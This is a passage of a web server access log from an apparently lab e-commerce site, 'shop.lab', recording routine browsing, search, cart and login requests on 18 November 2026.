/favicon.ico HTTP/1.1\" 200 8831 \"-\" \"Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0 Safari/537.36\"\n100.64.3.90 - - [18/Nov/2026:05:34:26 +0530] \"GET /search?q=wireless+mouse HTTP/1.1\" 200 1288 \"-\" \"Mozilla/5.0 (iPhone; CPU iPhone OS 18_1 like Mac OS X) AppleWebKit/605.1.15 Mobile/15E148\"\n100.64.3.90 - - [18/Nov/2026:05:37:25 +0530] \"GET /account/orders HTTP/1.1\" 200 7642 \"http://shop.lab/\" \"Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0 Safari/537.36\"\n203.0.113.9 - - [18/Nov/2026:05:40:05 +0530] \"GET /cart HTTP/1.1\" 200 7578 \"http://shop.lab/\" \"Mozilla/5.0 (Macintosh; Intel Mac OS X 14_7) AppleWebKit/605.1.15 Version/18.1 Safari/605.1.15\"\n100.64.12.7 - - [18/Nov/2026:05:43:06 +0530] \"GET /static/css/site.css HTTP/1.1\" 200 2994 \"-\" \"Mozilla/5.0 (Linux; Android 15; Pixel 8) AppleWebKit/537.36 Chrome/131.0 Mobile Safari/537.36\"\n192.0.2.18 - - [18/Nov/2026:05:45:47 +0530] \"GET /products?category=laptops HTTP/1.1\" 200 4081 \"http://shop.lab/\" \"Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0 Safari/537.36\"\n203.0.113.9 - - [18/Nov/2026:05:46:37 +0530] \"GET /search?q=usb-c+hub HTTP/1.1\" 200 5181 \"http://shop.lab/\" \"Mozilla/5.0 (Linux; Android 15; Pixel 8) AppleWebKit/537.36 Chrome/131.0 Mobile Safari/537.36\"\n100.64.3.90 - - [18/Nov/2026:05:49:00 +0530] \"GET /products/2210 HTTP/1.1\" 200 7883 \"http://shop.lab/\" \"Mozilla/5.0 (iPhone; CPU iPhone OS 18_1 like Mac OS X) AppleWebKit/605.1.15 Mobile/15E148\"\n203.0.113.9 - - [18/Nov/2026:05:51:53 +0530] \"GET /favicon.ico HTTP/1.1\" 200 1543 \"-\" \"Mozilla/5.0 (Linux; Android 15; Pixel 8) AppleWebKit/537.36 Chrome/131.0 Mobile Safari/537.36\"\n192.0.2.18 - - [18/Nov/2026:05:55:51 +0530] \"POST /cart/add HTTP/1.1\" 302 0 \"-\" \"Mozilla/5.0 (Linux; Android 15; Pixel 8) AppleWebKit/537.36 Chrome/131.0 Mobile Safari/537.36\"\n172.16.40.12 - - [18/Nov/2026:05:57:23 +0530] \"GET /favicon.ico HTTP/1.1\" 200 8422 \"http://shop.lab/\" \"Mozilla/5.0 (iPhone; CPU iPhone OS 18_1 like Mac OS X) AppleWebKit/605.1.15 Mobile/15E148\"\n198.51.100.61 - - [18/Nov/2026:05:59:46 +0530] \"POST /cart/add HTTP/1.1\" 302 0 \"http://shop.lab/\" \"Mozilla/5.0 (Macintosh; Intel Mac OS X 14_7) AppleWebKit/605.1.15 Version/18.1 Safari/605.1.15\"\n100.64.12.7 - - [18/Nov/2026:06:01:28 +0530] \"GET /static/css/site.css HTTP/1.1\" 200 4312 \"http://shop.lab/\" \"Mozilla/5.0 (Macintosh; Intel Mac OS X 14_7) AppleWebKit/605.1.15 Version/18.1 Safari/605.1.15\"\n192.0.2.18 - - [18/Nov/2026:06:05:06 +0530] \"GET / HTTP/1.1\" 200 5613 \"-\" \"Mozilla/5.0 (Macintosh; Intel Mac OS X 14_7) AppleWebKit/605.1.15 Version/18.1 Safari/605.1.15\"\n192.0.2.18 - - [18/Nov/2026:06:08:53 +0530] \"GET /search?q=wireless+mouse HTTP/1.1\" 200 2892 \"-\" \"Mozilla/5.0 (Macintosh; Intel Mac OS X 14_7) AppleWebKit/605.1.15 Version/18.1 Safari/605.1.15\"\n198.51.100.61 - - [18/Nov/2026:06:09:45 +0530] \"GET /favicon.ico HTTP/1.1\" 200 2044 \"http://shop.lab/\" \"Mozilla/5.0 (Macintosh; Intel Mac OS X 14_7) AppleWebKit/605.1.15 Version/18.1 Safari/605.1.15\"\n198.51.100.23 - - [18/Nov/2026:06:12:01 +0530] \"GET /static/css/site.css HTTP/1.1\" 200 2761 \"-\" \"Mozilla/5.0 (Macintosh; Intel Mac OS X 14_7) AppleWebKit/605.1.15 Version/18.1 Safari/605.1.15\"\n192.0.2.144 - - [18/Nov/2026:06:13:00 +0530] \"GET /search?q=usb-c+hub HTTP/1.1\" 200 4742 \"-\" \"Mozilla/5.0 (Linux; Android 15; Pixel 8) AppleWebKit/537.36 Chrome/131.0 Mobile Safari/537.36\"\n192.0.2.144 - - [18/Nov/2026:06:15:01 +0530] \"GET /favicon.ico HTTP/1.1\" 200 5783 \"-\" \"Mozilla/5.0 (Macintosh; Intel Mac OS X 14_7) AppleWebKit/605.1.15 Version/18.1 Safari/605.1.15\"\n100.64.3.90 - - [18/Nov/2026:06:18:01 +0530] \"GET /favicon.ico HTTP/1.1\" 200 988 \"http://shop.lab/\" \"Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0 Safari/537.36\"\n172.16.40.12 - - [18/Nov/2026:06:21:16 +0530] \"GET /products/2210 HTTP/1.1\" 200 1880 \"-\" \"Mozilla/5.0 (Macintosh; Intel Mac OS X 14_7) AppleWebKit/605.1.15 Version/18.1 Safari/605.1.15\"\n192.0.2.144 - - [18/Nov/2026:06:24:50 +0530] \"GET /search?q=usb-c+hub HTTP/1.1\" 200 3125 \"-\" \"Mozilla/5.0 (Linux; Android 15; Pixel 8) AppleWebKit/537.36 Chrome/131.0 Mobile Safari/537.36\"\n198.51.100.61 - - [18/Nov/2026:06:25:21 +0530] \"GET /static/js/app.js HTTP/1.1\" 200 1319 \"http://shop.lab/\" \"Mozilla/5.0 (Linux; Android 15; Pixel 8) AppleWebKit/537.36 Chrome/131.0 Mobile Safari/537.36\"\n203.0.113.9 - - [18/Nov/2026:06:27:31 +0530] \"GET /products/2210 HTTP/1.1\" 200 7151 \"http://shop.lab/\" \"Mozilla/5.0 (iPhone; CPU iPhone OS 18_1 like Mac OS X) AppleWebKit/605.1.15 Mobile/15E148\"\n192.0.2.18 - - [18/Nov/2026:06:28:11 +0530] \"POST /login HTTP/1.1\" 302 0 \"-\" \"Mozilla/5.0 (Macintosh; Intel Mac OS X 14_7) AppleWebKit/605.1.15 Version/18.1 Safari/605.1.15\"\n100.64.12.7 - - [18/Nov/2026:06:29:07 +0530] \"GET /search?q=usb-c+hub HTTP/1.1\" 200 4561 \"http://shop.lab/\" \"Mozilla/5.0 (Macintosh; Intel Mac OS X 14_7) AppleWebKit/605.1.15 Version/18.1 Safari/605.1.15\"\n100.64.3.90 - - [18/Nov/2026:06:29:29 +0530] \"GET /cart HTTP/1.1\" 200 2988 \"http://shop.lab/\" \"Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0 Safari/537.36\"\n172.16.40.12 - - [18/Nov/2026:06:31:17 +0530] \"GET /account/orders HTTP/1.1\" 200 7351 \"http://shop.lab/\" \"Mozilla/5.0 (Linux; Android 15; Pixel 8) AppleWebKit/537.36 Chrome/131.0 Mobile Safari/537.36\"\n100.64.12.7 - - [18/Nov/2026:06:32:54 +0530] \"GET /search?q=wireless+mouse HTTP/1.1\" 200 8316 \"http://shop.lab/\" \"Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0 Safari/537.36\"\n198.51.100.61 - - [18/Nov/2026:06:35:40 +0530] \"POST /login HTTP/1.1\" 302 0 \"http://shop.lab/\" \"Mozilla/5.0 (Linux; Android 15; Pixel 8) AppleWebKit/537.36 Chrome/131.0 Mobile Safari/537.36\"\n192.0.2.18 - - [18/Nov/2026:06:39:32 +0530] \"GET /cart HTTP/1.1\" 200 532 \"-\" \"Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0 Safari/537.36\"\n100.64.3.90 - - [18/Nov/2026:06:43:02 +0530] \"GET /favicon.ico HTTP/1.1\" 200 5089 \"-\" \"Mozilla/5.0 (iPhone; CPU iPhone OS 18_1 like Mac OS X) AppleWebKit/605.1.15 Mobile/15E148\"\n100.64.12.7 - - [18/Nov/2026:06:44:52 +0530] \"GET /account/orders HTTP/1.1\" 200 3515 \"-\" \"Mozilla/5.0 (Linux; Android 15; Pixel 8) AppleWebKit/537.36 Chrome/131.0 Mobile Safari/537.36\"\n203.0.113.9 - - [18/Nov/2026:06:48:16 +0530] \"GET /account/orders HTTP/1.1\" 200 1991 \"http://shop.lab/\" \"Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0 Safari/537.36\"\n198.51.100.23 - - [18/Nov/2026:06:50:28 +0530] \"POST /login HTTP/1.1\" 302 0 \"http://shop.lab/\" \"Mozilla/5.0 (iPhone; CPU iPhone OS 18_1 like Mac OS X) AppleWebKit/605.1.15 Mobile/15E148\"\n198.51.100.61 - - [18/Nov/2026:06:52:03 +0530] \"GET /static/css/site.css HTTP/1.1\" 200 7207 \"http://shop.lab/\" \"Mozilla/5.0 (iPhone; CPU iPhone OS 18_1 like Mac OS X) AppleWebKit/605.1.15 Mobile/15E148\"\n198.51.100.61 - - [18/Nov/2026:06:55:44 +0530] \"GET /login HTTP/1.1\" 200 8621 \"-\" \"Mozilla/5.0 (Linux; Android 15; Pixel 8) AppleWebKit/537.36 Chrome/131.0 Mobile Safari/537.36\"\n100.64.3.90 - - [18/Nov/2026:06:57:09 +0530] \"GET /static/js/app.js HTTP/1.1\" 200 5235 \"-\" \"Mozilla/5.0 (Linux; Android 15; Pixel 8) AppleWebKit/537.36 Chrome/131.0 Mobile Safari/537.36\"\n192.0.2.144 - - [18/Nov/2026:06:59:28 +0530] \"GET /products/1042 HTTP/1.1\" 200 4096 \"-\" \"Mozilla/5.0 (Macintosh; Intel Mac OS X 14_7) AppleWebKit/605.1.15 Version/18.1 Safari/605.1.15\"\n198.51.100.61 - - [18/Nov/2026:07:03:13 +0530] \"GET /products?category=laptops HTTP/1.1\" 200 6864 \"http://shop.lab/\" \"Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0 Safari/537.36\"\n100.64.3.90 - - [18/Nov/2026:07:04:04 +0530] \"POST /cart/add HTTP/1.1\" 302 0 \"-\" \"Mozilla/5.0 (Linux; Android 15; Pixel 8) AppleWebKit/537.36 Chrome/131.0 Mobile Safari/537.36\"\n198.51.100.61 - - [18/Nov/2026:07:07:54 +0530] \"GET /products?category=laptops HTTP/1.1\" 200 4230 \"http://shop.lab/\" \"Mozilla/5.0 (Macintosh; Intel Mac OS X 14_7) AppleWebKit/605.1.15 Version/18.1 Safari/605.1.15\"\n198.51.100.61 - - [18/Nov/2026:07:10:37 +0530] \"POST /login HTTP/1.1\" 302 0 \"-\" \"Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0 Safari/537.36\"\n172.16.40.12 - - [18/Nov/2026:07:12:55 +0530] \"GET /account/orders HTTP/1.1\" 200 7089 \"http://shop.lab/\" \"Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0 Safari/537.36\"\n172.16.40.12 - - [18/Nov/2026:07:13:24 +0530] \"GET /search?q=usb-c+hub HTTP/1.1\" 200 2302 \"http://shop.lab/\" \"Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0 Safari/537.36\"\n203.0.113.9 - - [18/Nov/2026:07:16:01 +0530] \"GET /search?q=wireless+mouse HTTP/1.1\" 200 7832 \"-\" \"Mozilla/5.0 (Linux; Android 15; Pixel 8) AppleWebKit/537.36 Chrome/131.0 Mobile Safari/537.36\"\n192.0.2.18 - - [18/Nov/2026:07:19:31 +0530] \"POST /login HTTP/1.1\" 302 0 \"-\" \"Mozilla/5.0 (iPhone; CPU iPhone OS 18_1 like Mac OS X) AppleWebKit/605.1.15 Mobile/15E148\"\n192.0.2.144 - - [18/Nov/2026:07:22:38 +0530] \"GET /favicon.ico HTTP/1.1\" 200 8417 \"-\" \"Mozilla/5.0 (Macintosh; Intel Mac OS X 14_7) AppleWebKit/605.1.15 Version/18.1 Safari/605.1.15\"\n198.51.100.23 - - [18/Nov/2026:07:24:09 +0530] \"GET /static/css/site.css HTTP/1.1\" 200 6470 \"http://shop.lab/\" \"Mozilla/5.0 (iPhone; CPU iPhone OS 18_1 like Mac OS X) AppleWebKit/605.1.15 Mobile/15E148\"\n198.51.100.61 - - [18/Nov/2026:07:25:29 +0530] \"GET /products?category=laptops HTTP/1.1\" 200 6418 \"http://shop.lab/\" \"Mozilla/5.0 (Linux; Android 15; Pixel 8) AppleWebKit/537.36 Chrome/131.0 Mobile Safari/537.36\"\n100.64.12.7 - - [18/Nov/2026:07:26:59 +0530] \"GET /products?category=laptops HTTP/1.1\" 200 7850 \"-\" \"Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0 Safari/537.36\"\n198.51.100.23 - - [18/Nov/2026:07:30:03 +0530] \"GET / HTTP/1.1\" 200 5864 \"-\" \"Mozilla/5.0 (iPhone; CPU iPhone OS 18_1 like Mac OS X) AppleWebKit/605.1.15 Mobile/15E148\"\n100.64.12.7 - - [18/Nov/2026:07:33:44 +0530] \"GET /products?category=laptops HTTP/1.1\" 200 3794 \"-\" \"Mozilla/5.0 (iPhone; CPU iPhone OS 18_1 like Mac OS X) AppleWebKit/605.1.15 Mobile/15E148\"\n198.51.100.61 - - [18/Nov/2026:07:35:03 +0530] \"GET /static/js/app.js HTTP/1.1\" 200 2817 \"http://shop.lab/\" \"Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0 Safari/537.36\"\n203.0.113.9 - - [18/Nov/2026:07:36:00 +0530] \"GET /login HTTP/1.1\" 200 4506 \"http://shop.lab/\" \"Mozilla/5.0 (iPhone; CPU iPhone OS 18_1 like Mac OS X) AppleWebKit/605.1.15 Mobile/15E148\"\n203.0.113.9 - - [18/Nov/2026:07:36:26 +0530] \"GET / HTTP/1.1\" 200 6269 \"-\" \"Mozilla/5.0 (iPhone; CPU iPhone OS 18_1 like Mac OS X) AppleWebKit/605.1.15 Mobile/15E148\"\n203.0.113.9 - - [18/Nov/2026:07:36:50 +0530] \"GET /cart HTTP/1.1\" 200 1258 \"-\" \"Mozilla/5.0 (iPhone; CPU iPhone OS 18_1 like Mac OS X) AppleWebKit/605.1.15 Mobile/15E148\"\n192.0.2.144 - - [18/Nov/2026:07:39:24 +0530] \"GET /static/css/site.css HTTP/1.1\" 200 1441 \"http://shop.lab/\" \"Mozilla/5.0 (Macintosh; Intel Mac OS X 14_7) AppleWebKit/605.1.15 Version/18.1 Safari/605.1.15\"\n192.0.2.144 - - [18/Nov/2026:07:41:16 +0530] \"GET /search?q=usb-c+hub HTTP/1.1\" 200 8654 \"-\" \"Mozilla/5.0 (iPhone; CPU iPhone OS 18_1 like Mac OS X) AppleWebKit/605.1.15 Mobile/15E148\"\n172.16.40.12 - - [18/Nov/2026:07:41:47 +0530] \"GET /search?q=usb-c+hub HTTP/1.1\" 200 910 \"-\" \"Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0 Safari/537.36\"\n192.0.2.18 - - [18/Nov/2026:07:45:43 +0530] \"GET /search?q=wireless+mouse HTTP/1.1\" 200 2168 \"-\" \"Mozilla/5.0 (Macintosh; Intel Mac OS X 14_7) AppleWebKit/605.1.15 Version/18.1 Safari/605.1.15\"\n192.0.2.144 - - [18/Nov/2026:07:47:56 +0530] \"GET /products?category=laptops HTTP/1.1\" 200 5677 \"http://shop.lab/\" \"Mozilla/5.0 (iPhone; CPU iPhone OS 18_1 like Mac OS X) AppleWebKit/605.1.15 Mobile/15E148\"\n198.51.100.61 - - [18/Nov/2026:07:49:26 +0530] \"GET /search?q=wireless+mouse HTTP/1.1\" 200 5231 \"-\" \"Mozilla/5.0 (Macintosh; Intel Mac OS X 14_7) AppleWebKit/605.1.15 Version/18.1 Safari/605.1.15\"\n192.0.2.144 - - [18/Nov/2026:07:51:36 +0530] \"GET /static/js/app.js HTTP/1.1\" 200 2274 \"http://shop.lab/\" \"Mozilla/5.0 (iPhone; CPU iPhone OS 18_1 like Mac OS X) AppleWebKit/605.1.15 Mobile/15E148\"\n192.0.2.18 - - [18/Nov/2026:07:52:54 +0530] \"POST /cart/add HTTP/1.1\" 302 0 \"http://shop.lab/\" \"Mozilla/5.0 (Macintosh; Intel Mac OS X 14_7) AppleWebKit/605.1.15 Version/18.1 Safari/605.1.15\"\n192.0.2.144 - - [18/Nov/2026:07:56:20 +0530] \"POST /cart/add HTTP/1.1\" 302 0 \"http://shop.lab/\" \"Mozilla/5.0 (Macintosh; Intel Mac OS X 14_7) AppleWebKit/605.1.15 Version/18.1 Safari/605.1.15\"\n198.51.100.61 - - [18/Nov/2026:07:57:45 +0530] \"GET /products/1042 HTTP/1.1\" 200 8170 \"http://shop.lab/\" \"Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0 Safari/537.36\"\n192.0.2.144 - - [18/Nov/2026:07:58:26 +0530] \"GET /search?q=wireless+mouse HTTP/1.1\" 200 1982 \"-\" \"Mozilla/5.0 (Linux; Android 15; Pixel 8) AppleWebKit/537.36 Chrome/131.0 Mobile Safari/537.36\"\n198.51.100.23 - - [18/Nov/2026:08:01:08 +0530] \"POST /login HTTP/1.1\" 302 0 \"-\" \"Mozilla/5.0 (Linux; Android 15; Pixel 8) AppleWebKit/537.36 Chrome/131.0 Mobile Safari/537.36\"\n198.51.100.61 - - [18/Nov/2026:08:03:13 +0530] \"GET /favicon.ico HTTP/1.1\" 200 7329 \"-\" \"Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0 Safari/537.36\"\n172.16.40.12 - - [18/Nov/2026:08:06:06 +0530] \"POST /cart/add HTTP/1.1\" 302 0 \"-\" \"Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0 Safari/537.36\"\n203.0.113.9 - - [18/Nov/2026:08:07:20 +0530] \"GET /account/orders HTTP/1.1\" 200 8300 \"-\" \"Mozilla/5.0 (iPhone; CPU iPhone OS 18_1 like Mac OS X) AppleWebKit/605.1.15 Mobile/15E148\"\n198.51.100.61 - - [18/Nov/2026:08:09:09 +0530] \"GET /products?category=laptops HTTP/1.1\" 200 4964 \"-\" \"Mozilla/5.0 (iPhone; CPU iPhone OS 18_1 like Mac OS X) AppleWebKit/605.1.15 Mobile/15E148\"\n198.51.100.23 - - [18/Nov/2026:08:13:05 +0530] \"POST /login HTTP/1.1\" 302 0 \"http://shop.lab/\" \"Mozilla/5.0 (Linux; Android 15; Pixel 8) AppleWebKit/537.36 Chrome/131.0 Mobile Safari/537.36\"\n172.16.40.12 - - [18/Nov/2026:08:14:34 +0530] \"POST /cart/add HTTP/1.1\" 302 0 \"http://shop.lab/\" \"Mozilla/5.0 (Linux; Android 15; Pixel 8) AppleWebKit/537.36 Chrome/131.0 Mobile Safari/537.36\"\n192.0.2.18 - - [18/Nov/2026:08:15:30 +0530] \"GET /products?category=laptops HTTP/1.1\" 200 2724 \"http://shop.lab/\" \"Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0 Safari/537.36\"\n100.64.12.7 - - [18/Nov/2026:08:18:05 +0530] \"GET /search?q=wireless+mouse HTTP/1.1\" 200 7278 \"http://shop.lab/\" \"Mozilla/5.0 (Macintosh; Intel Mac OS X 14_7) AppleWebKit/605.1.15 Version/18.1 Safari/605.1.15\"\n172.16.40.12 - - [18/Nov/2026:08:19:59 +0530] \"GET /static/css/site.css HTTP/1.1\" 200 5714 \"-\" \"Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0 Safari/537.36\"\n203.0.113.9 - - [18/Nov/2026:08:20:58 +0530] \"GET /static/js/app.js HTTP/1.1\" 200 1215 \"http://shop.lab/\" \"Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0 Safari/537.36\"\n192.0.2.18 - - [18/Nov/2026:08:24:07 +0530] \"GET /search?q=usb-c+hub HTTP/1.1\" 200 7642 \"http://shop.lab/\" \"Mozilla/5.0 (Macintosh; Intel Mac OS X 14_7) AppleWebKit/605.1.15 Version/18.1 Safari/605.1.15\"\n192.0.2.144 - - [18/Nov/2026:08:27:40 +0530] \"POST /cart/add HTTP/1.1\" 302 0 \"http://shop.lab/\" \"Mozilla/5.0 (Macintosh; Intel Mac OS X 14_7) AppleWebKit/605.1.15 Version/18.1 Safari/605.1.15\"\n100.64.3.90 - - [18/Nov/2026:08:30:53 +0530] \"GET /login HTTP/1.1\" 200 5453 \"http://shop.lab/\" \"Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0 Safari/537.36\"\n198.51.100.23 - - [18/Nov/2026:08:33:46 +0530] \"GET / HTTP/1.1\" 200 3749 \"-\" \"Mozilla/5.0 (Linux; Android 15; Pixel 8) AppleWebKit/537.36 Chrome/131.0 Mobile Safari/537.36\"\n203.0.113.9 - - [18/Nov/2026:08:37:22 +0530] \"GET /static/js/app.js HTTP/1.1\" 200 4586 \"http://shop.lab/\" \"Mozilla/5.0 (Linux; Android 15; Pixel 8) AppleWebKit/537.36 Chrome/131.0 Mobile Safari/537.36\"\n100.64.3.90 - - [18/Nov/2026:08:37:43 +0530] \"GET /static/css/site.css HTTP/1.1\" 200 7455 \"http://shop.lab/\" \"Mozilla/5.0 (iPhone; CPU iPhone OS 18_1 like Mac OS X) AppleWebKit/605.1.15 Mobile/15E148\"\n100.64.12.7 - - [18/Nov/2026:08:40:19 +0530] \"GET /login HTTP/1.1\" 200 6202 \"http://shop.lab/\" \"Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0 Safari/537.36\"\n198.51.100.23 - - [18/Nov/2026:08:43:48 +0530] \"GET /search?q=wireless+mouse HTTP/1.1\" 200 707 \"-\" \"Mozilla/5.0 (Macintosh; Intel Mac OS X 14_7) AppleWebKit/605.1.15 Version/18.1 Safari/605.1.15\"\n198.51.100.61 - - [18/Nov/2026:08:47:48 +0530] \"POST /login HTTP/1.1\" 302 0 \"-\" \"Mozilla/5.0 (Macintosh; Intel Mac OS X 14_7) AppleWebKit/605.1.15 Version/18.1 Safari/605.1.15\"\n172.16.40.12 - - [18/Nov/2026:08:49:54 +0530] \"GET /products?category=laptops HTTP/1.1\" 200 7036 \"-\" \"Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0 Safari/537.36\"\n100.64.3.90 - - [18/Nov/2026:08:50:57 +0530] \"GET /favicon.ico HTTP/1.1\" 200 6328 \"http://shop.lab/\" \"Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0 Safari/537.36\"\n100.64.12.7 - - [18/Nov/2026:08:51:44 +0530] \"GET /search?q=wireless+mouse HTTP/1.1\" 200 6960 \"http://shop.lab/\" \"Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0 Safari/537.36\"\n198.51.100.61 - - [18/Nov/2026:08:53:23 +0530] \"GET /products/2210 HTTP/1.1\" 200 5856 \"http://shop.lab/\" \"Mozilla/5.0 (iPhone; CPU iPhone OS 18_1 like Mac OS X) AppleWebKit/605.1.15 Mobile/15E148\"\n192.0.2.144 - - [18/Nov/2026:08:56:25 +0530] \"GET /login HTTP/1.1\" 200 8755 \"-\" \"Mozilla/5.0 (iPhone; CPU iPhone OS 18_1 like Mac OS X) AppleWebKit/605.1.15 Mobile/15E148\"\n198.51.100.61 - - [18/Nov/2026:08:58:14 +0530] \"GET /static/css/site.css HTTP/1.1\" 200 2819 \"http://shop.lab/\" \"Mozilla/5.0 (iPhone; CPU iPhone OS 18_1 like Mac OS X) AppleWebKit/605.1.15 Mobile/15E148\"\n100.64.12.7 - - [18/Nov/2026:08:59:39 +0530] \"GET /products/1042 HTTP/1.1\" 200 2904 \"http://shop.lab/\" \"Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0 Safari/537.36\"\n100.64.3.90 - - [18/Nov/2026:09:03:16 +0530] \"GET /search?q=usb-c+hub HTTP/1.1\" 200 7754 \"-\" \"Mozilla/5.0 (Linux; Android 15; Pixel 8) AppleWebKit/537.36 Chrome/131.0 Mobile Safari/537.36\"\n198.51.100.61 - - [18/Nov/2026:09:06:16 +0530] \"GET /products/1042 HTTP/1.1\" 200 7605 \"http://shop.lab/\" \"Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0 Safari/537.36\"\n172.16.40.12 - - [18/Nov/2026:09:09:17 +0530] \"GET /static/js/app.js HTTP/1.1\" 200 4900 \"http://shop.lab/\" \"Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0 Safari/537.36\"\n172.16.40.12 - - [18/Nov/2026:09:09:55 +0530] \"GET /search?q=usb-c+hub HTTP/1.1\" 200 7804 \"http://shop.lab/\" \"Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0 Safari/537.36\"\n172.16.40.12 - - [18/Nov/2026:09:13:47 +0530] \"GET /products?category=laptops HTTP/1.1\" 200 1879 \"http://shop.lab/\" \"Mozilla/5.0 (Macintosh; Intel Mac OS X 14_7) AppleWebKit/605.1.15 Version/18.1 Safari/605.1.15\"\n198.51.100.23 - - [18/Nov/2026:09:16:28 +0530] \"GET /search?q=usb-c+hub HTTP/1.1\" 200 3484 \"-\" \"Mozilla/5.0 (Linux; Android 15; Pixel 8) AppleWebKit/537.36 Chrome/131.0 Mobile Safari/537.36\"\n203.0.113.9 - - [18/Nov/2026:09:18:56 +0530] \"GET / HTTP/1.1\" 200 7781 \"-\" \"Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0 Safari/537.36\"\n198.51.100.61 - - [18/Nov/2026:09:22:50 +0530] \"GET /static/css/site.css HTTP/1.1\" 200 1781 \"http://shop.lab/\" \"Mozilla/5.0 (iPhone; CPU iPhone OS 18_1 like Mac OS X) AppleWebKit/605.1.15 Mobile/15E148\"\n100.64.3.90 - - [18/Nov/2026:09:26:11 +0530] \"GET /search?q=usb-c+hub HTTP/1.1\" 200 8986 \"http://shop.lab/\" \"Mozilla/5.0 (iPhone; CPU iPhone OS 18_1 like Mac OS X) AppleWebKit/605.1.15 Mobile/15E148\"\n192.0.2.18 - - [18/Nov/2026:09:27:43 +0530] \"GET /search?q=wireless+mouse HTTP/1.1\" 200 5943 \"-\" \"Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0 Safari/537.36\"\n198.51.100.61 - - [18/Nov/2026:09:30:48 +0530] \"GET /products?category=laptops HTTP/1.1\" 200 5801 \"-\" \"Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0 Safari/537.36\"\n172.16.40.12 - - [18/Nov/2026:09:32:46 +0530] \"GET /cart HTTP/1.1\" 200 2863 \"http://shop.lab/\" \"Mozilla/5.0 (Linux; Android 15; Pixel 8) AppleWebKit/537.36 Chrome/131.0 Mobile Safari/537.36\"\n203.0.113.9 - - [18/Nov/2026:09:35:55 +0530] \"POST /cart/add HTTP/1.1\" 302 0 \"-\" \"Mozilla/5.0 (Linux; Android 15; Pixel 8) AppleWebKit/537.36 Chrome/131.0 Mobile Safari/537.36\"\n192.0.2.18 - - [18/Nov/2026:09:39:13 +0530] \"GET /products/1042 HTTP/1.1\" 200 1788 \"-\" \"Mozilla/5.0 (Linux; Android 15; Pixel 8) AppleWebKit/537.36 Chrome/131.0 Mobile Safari/537.36\"\n198.51.100.61 - - [18/Nov/2026:09:42:17 +0530] \"GET /favicon.ico HTTP/1.1\" 200 2493 \"-\" \"Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0 Safari/537.36\"\n198.51.100.61 - - [18/Nov/2026:09:44:25 +0530] \"GET / HTTP/1.1\" 200 6340 \"http://shop.lab/\" \"Mozilla/5.0 (Linux; Android 15; Pixel 8) AppleWebKit/537.36 Chrome/131.0 Mobile Safari/537.36\"\n198.51.100.61 - - [18/Nov/2026:09:45:39 +0530] \"GET /static/js/app.js HTTP/1.1\" 200 8367 \"http://shop.lab/\" \"Mozilla/5.0 (iPhone; CPU iPhone OS 18_1 like Mac OS X) AppleWebKit/605.1.15 Mobile/15E148\"\n203.0.113.9 - - [18/Nov/2026:09:46:34 +0530] \"GET /products?category=laptops 